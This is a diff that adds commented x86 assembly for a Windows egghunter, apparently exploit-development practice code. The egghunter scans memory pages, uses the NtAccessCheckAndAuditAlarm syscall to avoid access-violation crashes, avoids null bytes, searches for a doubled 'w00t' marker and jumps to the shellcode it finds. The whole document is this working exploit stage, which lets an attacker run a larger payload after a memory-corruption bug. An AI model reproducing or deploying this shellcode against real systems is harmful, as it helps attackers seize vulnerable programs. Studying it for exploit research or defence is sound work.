@@ -1,0 +1,35 @@
+egghunter:
+  ; Prepare EDX by setting the low 12 bits
+  or dx, 0x0fff     
+  inc edx           ; Round EDX to a mem page boundary
+  push edx          ; Save to stack
+  
+  ; push 0x1C6         ; syscall number for NtAccessCheckAndAuditAlarm, however this approach will produce nullbytes
+  ; pop eax
+  
+  ; getting syscall for: NtAccessCheckAndAuditAlarm by first calculating the number with negation
+  mov eax, 0xfffffe3a
+  neg eax
+  ;;
+
+  int 0x2e          ; Perform the syscall
+  cmp al, 0x5       ; Check if access violation occured: 0xc0000005
+  pop edx           ; Get EDX
+  je 0x0            ; If access violation was received, move to the next page
+  mov eax, 0x74303077 ; w00t
+  mov edi, edx      ; Move the mem page start address to edi
+
+  ; Option 1, explicit checking with 2 scasd
+  ; scasd             ; Compare eax with a dword at edi and advance to edi + 4
+  ; jne 0x5           ; If not found go back and move to the next mem page
+  ; scasd             ; Compare and check for the second egg string
+  ; jne 0x5
+  
+  ; Option 2, make use of the repe instruction, 2 bytes longer..
+  xor ecx, ecx        ; Zero out ecx
+  mov cl, 0x2         ; Scan exactly 2 DWORDs
+  repe scasd          ; repeat while equal (ZF==1) and ECX != 0
+  jne 0x5             ; If not match move to next mem page
+
+  ; 
+  jmp edi           ; If there is a match jump to the address
